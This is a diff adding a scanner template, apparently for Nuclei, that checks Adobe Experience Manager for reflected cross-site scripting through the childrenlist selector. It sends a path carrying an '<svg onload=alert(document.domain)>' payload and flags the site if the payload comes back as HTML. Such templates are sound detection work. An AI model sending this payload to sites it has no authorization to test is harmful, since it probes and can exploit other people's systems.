@@ -1,0 +1,30 @@
+id: aem-xss-childlist-selector
+info:
+  name: Adobe Experience Manager - Cross-Site Scripting
+  severity: high
+  tags:
+  - xss
+  - aem
+  - adobe
+  - misconfig
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/etc/designs/xh1x.childrenlist.json//<svg onload=alert(document.domain)>.html'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - <svg onload=alert(document.domain)>
+    - '{"path":"/etc/designs/xh1x.childrenlist.json'
+  - type: word
+    part: header
+    condition: or
+    words:
+    - text/html
+  - type: status
+    status:
+    - 200
